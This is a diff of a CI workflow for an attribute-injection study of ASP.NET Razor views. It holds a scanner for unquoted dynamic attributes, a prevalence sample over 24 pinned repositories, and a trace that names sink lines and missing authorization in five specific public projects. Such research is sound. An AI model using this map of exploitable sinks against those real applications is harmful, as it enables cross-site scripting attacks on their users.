+          node -e "console.log('E162|PLAYWRIGHT_CORE='+require('$ROOT/test/node_modules/playwright-core/package.json').version)" || true
+          CHROME=$(command -v google-chrome || command -v google-chrome-stable || command -v chromium || command -v chromium-browser || true)
+          echo "E162|CHROME=$CHROME"
+          if [ -n "$CHROME" ]; then "$CHROME" --version || true; fi
+          echo "CHROME=$CHROME" >> "$GITHUB_ENV"
+      - name: Run no-click / click / sink-shape arms on both trains
+        shell: bash
+        run: |
+          set -uo pipefail
+          ROOT=/tmp/e162r3
+          export CHROME="${CHROME:-}"
+          for spec in "net11.0 5411 net11" "net10.0 5421 net10"; do
+            set -- $spec
+            bash "$ROOT/drive-train.sh" "$1" "$2" "$3" || echo "E162|ARM_FAIL|$3"
+          done
+          echo "E162|PROBE_DONE|utc=$(date -u +%Y-%m-%dT%H:%M:%SZ)"
+  sample:
+    runs-on: ubuntu-latest
+    timeout-minutes: 45
+    steps:
+      - name: Materialize scanner + pinned sample
+        shell: bash
+        run: |
+          set -euo pipefail
+          mkdir -p /tmp/e162r3-jobs
+          cat > /tmp/e162r3-jobs/scan_unquoted.py <<'E162R3SCAN'
+          #!/usr/bin/env python3
+          """scan_unquoted.py - find UNQUOTED dynamic attribute values in .cshtml (Razor).
+
+          A dynamic attribute is a source attribute whose value contains '@' (a Razor
+          expression).  It is UNQUOTED when the source has no quote character immediately
+          after '='.  Those are the values the Razor writer feeds to HtmlEncoder in a
+          quoted-context encoder and then emits with no delimiters, so a space in user
+          data ends the value and starts new attributes (HTML tokenizer, unquoted
+          attribute value state).
+
+          Deliberately conservative:
+            * only real .cshtml start tags whose tag name is a known HTML element
+            * skips <script> and <style> element content
+            * strips Razor comments @* ... *@
+            * skips asp-* tag-helper attributes (they are consumed server-side and never
+              emitted as HTML attributes)
+            * skips Razor expressions @(...) / @Foo(...) while scanning quotes, so a
+              double quote inside a C# argument list does not look like an HTML delimiter
+            * a match requires '@' inside an unquoted value
+          It is a source scanner, not a full Razor parser. Every hit is printed with
+          file:line so it can be read; it is not used as a count without curation.
+          """
+          import json
+          import os
+          import re
+          import sys
+
+          TAGS = set("""a abbr address area article aside audio b base bdi bdo blockquote body br
+          button canvas caption cite code col colgroup data datalist dd del details dfn dialog div dl dt
+          em embed fieldset figcaption figure footer form h1 h2 h3 h4 h5 h6 head header hgroup hr html i
+          iframe img input ins kbd label legend li link main map mark menu meta meter nav noscript object
+          ol optgroup option output p param picture pre progress q rp rt ruby s samp script section select
+          slot small source span strong style sub summary sup table tbody td template textarea tfoot th
+          thead time title tr track u ul var video wbr""".split())
+
+          # characters that may legally precede a start tag (avoid C# generics a<b, comparisons)
+          PRE_OK = set(" \t\r\n>}])/'\"=(")
+
+
+          def strip_razor_comments(s):
+              return re.sub(r"@\*.*?\*@", lambda m: " " * len(m.group(0)), s, flags=re.S)
+
+
+          def skip_razor(s, i):
+              """s[i] == '@'. Return index after the Razor expression (best effort)."""
+              n = len(s)
+              j = i + 1
+              if j < n and s[j] == "(":
+                  depth = 0
+                  while j < n:
+                      c = s[j]
+                      if c == "(":
+                          depth += 1
+                      elif c == ")":
+                          depth -= 1
+                          if depth == 0:
+                              return j + 1
+                      j += 1
+                  return n
+              m = re.match(r"[A-Za-z_][A-Za-z0-9_.]*", s[j:])
+              if not m:
+                  return i + 1
+              j += m.end()
+              if j < n and s[j] == "(":
+                  depth = 0
+                  while j < n:
+                      c = s[j]
+                      if c == "(":
+                          depth += 1
+                      elif c == ")":
+                          depth -= 1
+                          if depth == 0:
+                              return j + 1
+                      j += 1
+                  return n
+              return j
+
+
+          def find_tag_end(s, j):
+              """Find '>' that ends a tag starting at body index j, Razor-aware."""
+              n = len(s)
+              q = None
+              k = j
+              while k < n:
+                  c = s[k]
+                  if c == "@":
+                      k = skip_razor(s, k)
+                      continue
+                  if q:
+                      if c == q:
+                          q = None
+                  elif c in "\"'":
+                      q = c
+                  elif c == ">":
+                      return k
+                  k += 1
+              return -1
+
+
+          def parse_attrs(tag):
+              out = []
+              i, n = 0, len(tag)
+              while i < n:
+                  while i < n and tag[i] in " \t\r\n/":
+                      i += 1
+                  if i >= n:
+                      break
+                  start = i
+                  while i < n and tag[i] not in " \t\r\n=/>":
+                      i += 1
+                  name = tag[start:i]
+                  if not name:
+                      i += 1
+                      continue
+                  quoted = None
+                  value = ""
+                  if i < n and tag[i] == "=":
+                      i += 1
+                      while i < n and tag[i] in " \t\r\n":
+                          i += 1
+                      if i < n and tag[i] in "\"'":
+                          quoted = tag[i]
+                          q = tag[i]
+                          i += 1
+                          vstart = i
+                          parts = []
+                          while i < n and tag[i] != q:
+                              if tag[i] == "@":
+                                  j = skip_razor(tag, i)
+                                  parts.append(tag[i:j])
+                                  i = j
+                                  continue
+                              parts.append(tag[i])
+                              i += 1
+                          value = "".join(parts)
+                          if i < n:
+                              i += 1
+                      else:
+                          vstart = i
+                          parts = []
+                          while i < n and tag[i] not in " \t\r\n>":
+                              if tag[i] == "@":
+                                  j = skip_razor(tag, i)
+                                  parts.append(tag[i:j])
+                                  i = j
+                                  continue
+                              parts.append(tag[i])
+                              i += 1
+                          value = "".join(parts)
+                  out.append({"name": name, "value": value, "quoted": quoted})
+              return out
+
+
+          def scan(text, path):
+              text = strip_razor_comments(text)
+              hits = []
+              i, n = 0, len(text)
+              line_starts = [0]
+              for m in re.finditer("\n", text):
+                  line_starts.append(m.end())
+              import bisect
+
+              while True:
+                  i = text.find("<", i)
+                  if i < 0:
+                      break
+                  if i > 0 and text[i - 1] not in PRE_OK:
+                      i += 1
+                      continue
+                  m = re.match(r"<([a-zA-Z][a-zA-Z0-9-]*)", text[i:])
+                  if not m:
+                      i += 1
+                      continue
+                  tagname = m.group(1).lower()
+                  if tagname not in TAGS:
+                      i += 1
+                      continue
+                  j = i + m.end()
+                  k = find_tag_end(text, j)
+                  if k < 0:
+                      break
+                  for a in parse_attrs(text[j:k]):
+                      if a["quoted"] is not None:
+                          continue
+                      if a["name"].lower().startswith("asp-"):
+                          continue
+                      if "@" not in a["value"]:
+                          continue
+                      line = bisect.bisect_right(line_starts, i)
+                      hits.append({"file": path, "line": line, "tag": tagname,
+                                   "attr": a["name"], "value": a["value"][:300]})
+                  if tagname in ("script", "style"):
+                      close = text.lower().find("</" + tagname, k)
+                      if close < 0:
+                          break
+                      i = close
+                  else:
+                      i = k + 1
+              return hits
+
+
+          def main():
+              roots = sys.argv[1:]
+              allhits, files = [], 0
+              for root in roots:
+                  for dp, dns, fns in os.walk(root):
+                      dns[:] = [d for d in dns if d not in (".git", "node_modules", "bin", "obj", "wwwroot", "lib")]
+                      for fn in fns:
+                          if not fn.lower().endswith(".cshtml"):
+                              continue
+                          p = os.path.join(dp, fn)
+                          files += 1
+                          try:
+                              t = open(p, encoding="utf-8", errors="replace").read()
+                          except OSError:
+                              continue
+                          for h in scan(t, p):
+                              allhits.append(h)
+              print(json.dumps({"cshtml_files_scanned": files, "hits": allhits}, indent=1))
+              sys.stderr.write("FILES=%d HITS=%d\n" % (files, len(allhits)))
+
+
+          if __name__ == "__main__":
+              main()
+          E162R3SCAN
+          cat > /tmp/e162r3-jobs/e162r3sample <<'E162R3SAMPLE'
+          #!/usr/bin/env python3
+          """E162 R3 prevalence sample: 24 repos drawn (seed 162) from a pinned 1000-repo frame
+          of the GitHub repo search '"asp.net" in:description language:C# fork:false', sort=stars,
+          per_page=100 pages 1-10 at 2026-12-14T08:4xZ, size<=120000 KB. Every repo is fetched at
+          the pinned commit that was resolved with git ls-remote at draw time; the runner re-downloads
+          and scans ALL .cshtml with the R2 scanner (same tool as the targeted census)."""
+          import json, math, os, subprocess, sys, hashlib
+          sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
+          from scan_unquoted import scan
+
+          REPOS = [
+              ("udndc/X.PagedList", "d8addadf88580301449d5e39a2d84d1a361ec397"),
+              ("mjebrahimi/AspNetCore.Unobtrusive.Ajax", "d5715a6aeaad96ea149b520e8c624863372682db"),
+              ("CodeMazeBlog/dapper-aspnetcore-webapi", "e73a1bcd23b6ff5de89f9f743eaf2329f745434c"),
+              ("MicrosoftDocs/mslearn-dotnet-cloudnative", "1f26ad13d037daf0dbdaf058ee79dba779627182"),
+              ("mrtylerzhou/AntFlow.net", "aeca04089871b42fea913eb5ed77e3e33e1fe08a"),
+              ("jamiekurtz/WebApi2Book", "e9b6241e39972cc785743b9505b25d134f142177"),
+              ("ldming-com/QQConnect", "e409fe9f0a4cf4e05816d1d42db0c0886910752a"),
+              ("aspnet/Blazor-Hackathon", "798ec083625654221bb953e2cbc556dc917cc2a6"),
+              ("robconery/mvc3", "35181e89d02aebef40709926a388050981839b93"),
+              ("rapPayne/WebGoat.Net", "866dfad023741761f63290af042e14ffc889fec1"),
+              ("aspnet/AuthSamples", "9f91caf973af61d093eef5f6707cc106e021c0d1"),
+              ("auth0-samples/auth0-aspnetcore-webapi-samples", "b138151a5956cf32a7583688eb77ddb98e600b8f"),
+              ("aspnet/AspNetCoreModule", "a02ffbde0f5fc476a1ffb6afc96c4391becbd64d"),
+              ("youssefbennour/AspNetCore.Starter", "784d23eda909cbb27a439e571a90d9260e1a0a59"),
+              ("aspnet/SignalR", "8c6ed160d84f58ce8edf06a1c74221ddc8983ee9"),
+              ("microsoft/ApplicationInsights-aspnetcore", "bfccb57e4f632fa2ee627dacedeaa55644c739f5"),
+              ("mo-esmp/Dynamic-Authorization", "1ae4de915907bc2170b4d68ab8ca2c7151d20781"),
+              ("damienbod/AspNetCoreWindowsAuth", "7a1b2cdaf60ec33bec363fb526301fe82dd2e6c0"),
+              ("tonysneed/Demo.AspNetCore-Nginx-Ssl", "c4f3d829ac414222b81a77a302a92ca79ecf077a"),
+              ("fpetru/WebApiMongoDB", "cc47af8c595746a4cc608cb0ba7952747054243c"),
+              ("miroslavpopovic/aspnetcore-workshop", "d9712b135685f78560b5c4d1a636220a4bbdb5f0"),
+              ("AnthonyGiretti/aspnetcore-grpc-samples", "708372c6942892368974334270445a1ede673f14"),
+              ("ivaylokenov/AspNetCore.Mvc.HttpActionResults", "16d546a8620a84f89bc667b6da03b2b4efddabc7"),
+              ("ardalis/ddd-guestbook", "c52c353fcef932707873841262563128adce9077"),
+          ]
+          DYNAMIC_RE = r'\w+\s*=\s*["\']?@'
+
+          def wilson(k, n, z=1.96):
+              if n == 0: return (0.0, 0.0, 0.0)
+              p = k / n
+              den = 1 + z*z/n
+              centre = (p + z*z/(2*n)) / den
+              half = z * math.sqrt(p*(1-p)/n + z*z/(4*n*n)) / den
+              return (p, max(0.0, centre-half), min(1.0, centre+half))
+
+          def sha256(path):
+              h = hashlib.sha256()
+              with open(path, 'rb') as f:
+                  for b in iter(lambda: f.read(1 << 20), b''):
+                      h.update(b)
+              return h.hexdigest()
+
+          ROOT = '/tmp/e162r3-sample'
+          os.makedirs(ROOT, exist_ok=True)
+          tot_files = tot_dyn = tot_hits = 0
+          repos_cshtml = repos_dyn = repos_hit = 0
+          for i, (repo, sha) in enumerate(REPOS):
+              d = os.path.join(ROOT, 'r%02d' % i)
+              tgz = os.path.join(ROOT, '%02d.tgz' % i)
+              code = subprocess.run(['curl', '-sSL', '-m', '300', '-o', tgz, '-w', '%{http_code}',
+                                     'https://codeload.github.com/%s/tar.gz/%s' % (repo, sha)],
+                                    capture_output=True, text=True).stdout.strip()
+              tsha = sha256(tgz) if os.path.exists(tgz) else '-'
+              if os.path.isdir(d):
+                  subprocess.run(['rm', '-rf', d])
+              os.makedirs(d, exist_ok=True)
+              if code == '200':
+                  subprocess.run(['tar', 'xzf', tgz, '-C', d, '--strip-components=1'], capture_output=True)
+              files = dyn = 0
+              hits = []
+              for dp, dns, fns in os.walk(d):
+                  dns[:] = [x for x in dns if x not in ('.git', 'node_modules', 'bin', 'obj', 'wwwroot', 'lib')]
+                  for fn in fns:
+                      if not fn.lower().endswith('.cshtml'):
+                          continue
+                      p = os.path.join(dp, fn)
+                      files += 1
+                      try:
+                          t = open(p, encoding='utf-8', errors='replace').read()
+                      except OSError:
+                          continue
+                      if __import__('re').search(DYNAMIC_RE, t):
+                          dyn += 1
+                      for h in scan(t, p):
+                          hits.append(h)
+              tot_files += files; tot_dyn += dyn; tot_hits += len(hits)
+              repos_cshtml += 1 if files else 0
+              repos_dyn += 1 if dyn else 0
+              repos_hit += 1 if hits else 0
+              print('SAMPLE|repo=%s|sha=%s|http=%s|tarball_sha256=%s|size=%d|files=%d|dynamic_files=%d|hits=%d'
+                    % (repo, sha, code, tsha[:16], os.path.getsize(tgz) if os.path.exists(tgz) else 0, files, dyn, len(hits)), flush=True)
+              for h in hits:
+                  print('SAMPLE_HIT|repo=%s|file=%s|line=%s|tag=%s|attr=%s|value=%s'
+                        % (repo, h['file'], h['line'], h.get('tag'), h.get('attr'), h.get('value', '')[:100]), flush=True)
+
+          print('RATE|files_scanned=%d|dynamic_attr_files=%d|hits=%d|repos=%d|repos_with_cshtml=%d|repos_with_dynamic=%d|repos_with_hits=%d'
+                % (tot_files, tot_dyn, tot_hits, len(REPOS), repos_cshtml, repos_dyn, repos_hit))
+          for label, k, n in [('file_hit_rate', tot_hits, tot_files),
+                              ('file_hit_rate_dynamic', tot_hits, tot_dyn),
+                              ('repo_hit_rate_cshtml', repos_hit, repos_cshtml),
+                              ('repo_hit_rate_all', repos_hit, len(REPOS))]:
+              p, lo, hi = wilson(k, n)
+              print('WILSON|%s|k=%d|n=%d|p=%0.4f|lo=%0.4f|hi=%0.4f' % (label, k, n, p, lo, hi))
+          print('SAMPLE_DONE|utc=' + __import__('datetime').datetime.utcnow().strftime('%Y-%m-%dT%H:%M:%SZ'))
+          E162R3SAMPLE
+      - name: Fetch 24 pinned trees and scan every .cshtml
+        shell: bash
+        run: |
+          set -uo pipefail
+          cd /tmp/e162r3-jobs
+          python3 e162r3sample
+          echo "E162|SAMPLE_JOB_EXIT=$?"
+  trace:
+    runs-on: ubuntu-latest
+    timeout-minutes: 45
+    steps:
+      - name: Materialize trace verifier
+        shell: bash
+        run: |
+          set -euo pipefail
+          mkdir -p /tmp/e162r3-jobs
+          cat > /tmp/e162r3-jobs/e162r3trace <<'E162R3TRACE'
+          #!/usr/bin/env python3
+          """E162 R3 writer/authorization trace at pinned commits.
+
+          Downloads the five cited repositories at the pinned commits and verifies, by exact substring,
+          each source fact the classification depends on. SOURCE-class evidence: this is a source read
+          on the public runner, not an execution of the upstream apps.
+          """
+          import hashlib, os, subprocess, sys, re
+
+          ROOT = '/tmp/e162r3-trace'
+          os.makedirs(ROOT, exist_ok=True)
+          REPOS = {
+              'allready': ('HTBox/allReady', 'b3d35a17c2d6538c38a2e6a52f1c2914702a6fb7'),
+              'carshop': ('SekulKamberov2/Car-Shop', 'edf8a4fd0a95228ed37b5ed82fe204238493b459'),
+              'weather': ('qaware/cloud-native-weather-dotnet', '6b89ae715ff7f53771dde6a09eb43f4274c76fda'),
+              'jpsmith': ('JonPSmith/EfCoreinAction-SecondEdition', '45da60c2f7d7964fecffcca83e450315e755ef51'),
+              'egitim5': ('duyguogunc/egitim5', '85d236b'),
+          }
+          SRC = os.environ.get('E162_TRACE_SRC', '')
+          if not SRC:
+              for name, (repo, sha) in REPOS.items():
+                  d = os.path.join(ROOT, name)
+                  tgz = os.path.join(ROOT, name + '.tgz')
+                  code = subprocess.run(['curl', '-sSL', '-m', '300', '-o', tgz, '-w', '%{http_code}',
+                                         f'https://codeload.github.com/{repo}/tar.gz/{sha}'],
+                                        capture_output=True, text=True).stdout.strip()
+                  subprocess.run(['rm', '-rf', d]); os.makedirs(d, exist_ok=True)
+                  subprocess.run(['tar', 'xzf', tgz, '-C', d, '--strip-components=1'], capture_output=True)
+                  print(f'TRACE_DL|name={name}|repo={repo}|sha={sha}|http={code}', flush=True)
+              SRC = ROOT
+
+          def read(rel):
+              p = os.path.join(SRC, rel)
+              try:
+                  return open(p, encoding='utf-8', errors='replace').read()
+              except OSError as e:
+                  return ''
+
+          CHECKS = [
+              # allReady: SiteAdmin-only org edit writes LogoUrl/WebUrl -> public campaign page
+              ('allready', 'allready/AllReadyApp/Web-App/AllReady/Areas/Admin/Controllers/OrganizationController.cs',
+               '[Authorize(nameof(UserType.SiteAdmin))]', 'org edit controller is SiteAdmin-only', 'present'),
+              ('allready', 'allready/AllReadyApp/Web-App/AllReady/Areas/Admin/ViewModels/Organization/OrganizationEditViewModel.cs',
+               '[Display(Name = "Logo URL")]', 'LogoUrl property has a Display name and no URL validator', 'present'),
+              ('allready', 'allready/AllReadyApp/Web-App/AllReady/Areas/Admin/ViewModels/Organization/OrganizationEditViewModel.cs',
+               'public string LogoUrl { get; set; }', 'LogoUrl is a free string', 'present'),
+              ('allready', 'allready/AllReadyApp/Web-App/AllReady/Views/Shared/_CampaignDetails.cshtml',
+               '<img src=@Model.ManagingOrganizationLogo alt="" img width="260" />', 'unquoted public-page sink', 'present'),
+              ('allready', 'allready/AllReadyApp/Web-App/AllReady/Views/Campaign/Details.cshtml',
+               '_CampaignDetails', 'public campaign Details view renders the partial', 'present'),
+              ('allready', 'allready/AllReadyApp/Web-App/AllReady/ViewModels/Campaign/CampaignViewModel.cs',
+               'ManagingOrganizationLogo = campaign.ManagingOrganization?.LogoUrl', 'LogoUrl flows to the view model', 'present'),
+              # Car-Shop: Admin area writes ImageUrl ([Url]) and Title (free string) -> public pages
+              ('carshop', 'carshop/CarShop.Web/Areas/Admin/Controllers/BaseAdminController.cs',
+               '[Authorize(Roles = WebConstants.Admin)]', 'admin area is role-gated', 'present'),
+              ('carshop', 'carshop/CarShop.Web/Areas/Admin/Models/Cars/CarFormModel.cs',
+               '[Url]', 'ImageUrl has [Url] validation', 'present'),
+              ('carshop', 'carshop/CarShop.Web/Areas/Admin/Models/Cars/CarFormModel.cs',
+               'public string Title { get; set; }', 'Title is a free string', 'present'),
+              ('carshop', 'carshop/CarShop.Web/Views/Home/Index.cshtml',
+               'src=@car.ImageUrl alt=@car.CarTitle', 'unquoted public home sink (both attrs)', 'present'),
+              ('carshop', 'carshop/CarShop.Web/Views/Cars/Details.cshtml',
+               'src=@Model.ImageUrl alt=@Model.Title', 'unquoted public details sink (both attrs)', 'present'),
+              # weather: server constants
+              ('weather', 'weather/DotnetWeather/Views/Weather/Index.cshtml',
+               'src=@Model.Weather.WeatherType.IconPath', 'unquoted weather sink', 'present'),
+              ('weather', 'weather/DotnetWeather/Models/WeatherType.cs',
+               'new WeatherType("Sunny", "icons/sunny.png")', 'IconPath is a server constant', 'present'),
+              # JonPSmith: anonymous page state reflects FilterValue into a hidden input, unquoted
+              ('jpsmith', 'jpsmith/BookApp/Views/Home/Index.cshtml',
+               'value=@Model.SortFilterPageData.PrevCheckState', 'unquoted hidden-input sink', 'present'),
+              ('jpsmith', 'jpsmith/ServiceLayer/BookServices/SortFilterPageOptions.cs',
+               'public string FilterValue { get; set; }', 'FilterValue is model-bound from the request', 'present'),
+              ('jpsmith', 'jpsmith/ServiceLayer/BookServices/SortFilterPageOptions.cs',
+               'return $"{(int) FilterBy},{FilterValue},{PageSize},{NumPages}";', 'PrevCheckState splices raw FilterValue', 'present'),
+              ('jpsmith', 'jpsmith/BookApp/Controllers/HomeController.cs',
+               '(SortFilterPageOptions options)', 'Index binds SortFilterPageOptions', 'present'),
+              ('jpsmith', 'jpsmith/BookApp/Controllers/HomeController.cs',
+               'Authorize', 'HomeController has no [Authorize] (anonymous)', 'absent'),
+              ('jpsmith', 'jpsmith/ServiceLayer/BookServices/Concrete/ListBooksService.cs',
+               'options.SetupRestOfDto(booksQuery);', 'state is computed before render', 'present'),
+              # egitim5 (MVC5): anonymous POST, no validation, public iframe sink
+              ('egitim5', 'egitim5/Egitim5/Views/Video/Index.cshtml',
+               'src=@item.VideoURL.Replace("watch?v=","embed/")', 'unquoted public iframe sink', 'present'),
+              ('egitim5', 'egitim5/Egitim5/Controllers/VideoController.cs',
+               'public ActionResult VideoEkle(Video yeni)', 'anonymous POST action', 'present'),
+              ('egitim5', 'egitim5/Egitim5/Controllers/VideoController.cs',
+               'Authorize', 'VideoController has no [Authorize]', 'absent'),
+              ('egitim5', 'egitim5/Egitim5/App_Start/FilterConfig.cs',
+               'filters.Add(new HandleErrorAttribute());', 'only HandleError is registered globally', 'present'),
+              ('egitim5', 'egitim5/Egitim5/App_Start/FilterConfig.cs',
+               'Authorize', 'no global Authorize filter', 'absent'),
+              ('egitim5', 'egitim5/Entity/Models/Video.cs',
+               'public string VideoURL { get; set; }', 'VideoURL has no validation attribute', 'present'),
+              ('egitim5', 'egitim5/Entity/Models/Video.cs',
+               '[Url]', 'no [Url] on VideoURL', 'absent'),
+          ]
+
+          fails = 0
+          for repo, rel, needle, label, mode in CHECKS:
+              text = read(rel)
+              found = needle in text
+              ok = found if mode == 'present' else (not found)
+              fails += 0 if ok else 1
+              print(f'TRACE|repo={repo}|file={rel}|check={label}|mode={mode}|ok={"yes" if ok else "NO"}', flush=True)
+
+          # ---- MVC5 (Razor 3 / System.Web.WebPages) attribute writer, source at a pinned commit ----
+          WP_SHA = '6ecc0c49f3aa9a940eec6a8570da02600b64422b'
+          wp = os.path.join(ROOT, 'WebPageExecutingBase.cs')
+          if not os.path.exists(wp) or os.path.getsize(wp) < 1000:
+              subprocess.run(['curl', '-sSL', '-m', '120', '-o', wp,
+                              f'https://raw.githubusercontent.com/aspnet/AspNetWebStack/{WP_SHA}/src/System.Web.WebPages/WebPageExecutingBase.cs'],
+                             capture_output=True)
+          wpt = open(wp, encoding='utf-8', errors='replace').read() if os.path.exists(wp) else ''
+          wpsha = hashlib.sha256(wpt.encode()).hexdigest() if wpt else '-'
+          print(f'TRACE_ENC|file=WebPageExecutingBase.cs|commit={WP_SHA}|bytes={len(wpt)}|sha256={wpsha}')
+          for label, needle in [
+              ('WriteAttributeTo writes the prefix', 'WritePositionTaggedLiteral(writer, pageVirtualPath, prefix);'),
+              ('attribute value is written through WriteTo', 'WriteTo(writer, stringValue);'),
+              ('MVC5 attribute writes use HtmlEncode, not an attribute encoder', 'writer.Write(HttpUtility.HtmlEncode(content));'),
+          ]:
+              ok = needle in wpt
+              fails += 0 if ok else 1
+              print(f'TRACE_ENC|check={label}|ok={"yes" if ok else "NO"}', flush=True)
+          print('TRACE_ENC|note=HttpUtility.HtmlEncode does not encode U+0020 (HTML encode set is <,>,&,\",\'); '
+                'the unquoted prefix/suffix come from the Razor parser; egitim5 line is the published source line.')
+
+          # ---- classification of all 18 traced occurrences (analysis over the receipts above) ----
+          CLASS = [
+              ('allready/AllReadyApp/Web-App/AllReady/Views/Shared/_CampaignDetails.cshtml:64', 'img src', 'ManagingOrganizationLogo=Org.LogoUrl', 'SiteAdmin org edit', 'public campaign page', 'admin-written public string', 'PR:H exec'),
+              ('allready/AllReadyApp/Web-App/AllReady/Pages/Index.cshtml:90', 'time value', 'ev.StartDate', 'server DateTime', 'public page', 'non-attacker value', 'no'),
+              ('allready/AllReadyApp/Web-App/AllReady/Pages/Index.cshtml:90', 'time value', 'ev.EndDate', 'server DateTime', 'public page', 'non-attacker value', 'no'),
+              ('allready/AllReadyApp/Web-App/AllReady/Areas/Admin/Views/Itinerary/Details.cshtml:137', 'td style', 'local string style=font-weight', 'server constant', 'admin-only page', 'non-attacker value', 'no'),
+              ('allready/AllReadyApp/Web-App/AllReady/Areas/Admin/Views/Itinerary/Details.cshtml:143', 'a href', 'server-built path + numeric ids', 'server constant', 'admin-only page', 'non-attacker value', 'no'),
+              ('allready/AllReadyApp/Web-App/AllReady/Areas/Admin/Views/Organization/Index.cshtml:49', 'a href', 'item.WebUrl', 'SiteAdmin org edit', 'admin-only page', 'admin-written, admin audience', 'PR:H admin'),
+              ('carshop/CarShop.Web/Areas/Admin/Views/Cars/Pricing.cshtml:14', 'input min', 'DataConstants.CarExtraMinPrice', 'server constant', 'admin-only page', 'non-attacker value', 'no'),
+              ('carshop/CarShop.Web/Areas/Admin/Views/Cars/Pricing.cshtml:20', 'input min', 'DataConstants.CarExtraMinDiscount', 'server constant', 'admin-only page', 'non-attacker value', 'no'),
+              ('carshop/CarShop.Web/Areas/Admin/Views/Cars/Pricing.cshtml:20', 'input max', 'DataConstants.CarExtraMaxDiscount', 'server constant', 'admin-only page', 'non-attacker value', 'no'),
+              ('carshop/CarShop.Web/Areas/Admin/Views/Cars/Pricing.cshtml:27', 'input min', 'DataConstants.CarExtraMinQuantity', 'server constant', 'admin-only page', 'non-attacker value', 'no'),
+              ('carshop/CarShop.Web/Views/ShoppingCart/Items.cshtml:84', 'input value', 'orderTotal (decimal)', 'server decimal', 'public page', 'non-attacker value', 'no'),
+              ('carshop/CarShop.Web/Views/Home/Index.cshtml:15', 'img src/alt', 'car.ImageUrl / car.CarTitle', 'Admin area', 'public home page', 'admin-written public string', 'PR:H via Title; ImageUrl [Url]-constrained'),
+              ('carshop/CarShop.Web/Views/Cars/Details.cshtml:5', 'img src/alt', 'Model.ImageUrl / Model.Title', 'Admin area', 'public details page', 'admin-written public string', 'PR:H via Title; ImageUrl [Url]-constrained'),
+              ('weather/DotnetWeather/Views/Weather/Index.cshtml:23', 'img src', 'WeatherType.IconPath', 'server constant', 'public page', 'non-attacker value', 'no'),
+              ('weather/DotnetWeather/Views/Weather/Index.cshtml:23', 'img alt', 'WeatherType.Name', 'server constant', 'public page', 'non-attacker value', 'no'),
+              ('jpsmith/BookApp/Views/Home/Index.cshtml:56', 'input hidden value', 'PrevCheckState splices FilterValue', 'ANONYMOUS request binding', 'public page', 'unprivileged reflected value', 'no exec: hidden input has no firing event'),
+          ]
+          for i, (where, attr, value, writer, audience, cls, outcome) in enumerate(CLASS, 1):
+              print(f'CLASS|{i:02d}|{where}|attr={attr}|value={value}|writer={writer}|audience={audience}|class={cls}|outcome={outcome}')
+          print('CLASS_COUNTS|rows=16|attributes=18|admin_written_public_string=5|admin_only_page=7|non_attacker_value=5|unprivileged_reflected=1|unprivileged_executable=0')
+          print('CLASS_NOTE|multi-attribute sinks: Home/Index and Cars/Details each carry src AND alt; 16 sink elements = 18 attributes')
+          print(f'TRACE_SUMMARY|checks={len(CHECKS)+3}|fails={fails}')
+          print('TRACE_DONE|utc=' + __import__('datetime').datetime.utcnow().strftime('%Y-%m-%dT%H:%M:%SZ'))
+          E162R3TRACE
+      - name: Fetch pinned sources and verify writer/auth receipts
+        shell: bash
+        run: |
+          set -uo pipefail
+          cd /tmp/e162r3-jobs
+          python3 e162r3trace
+          echo "E162|TRACE_JOB_EXIT=$?"
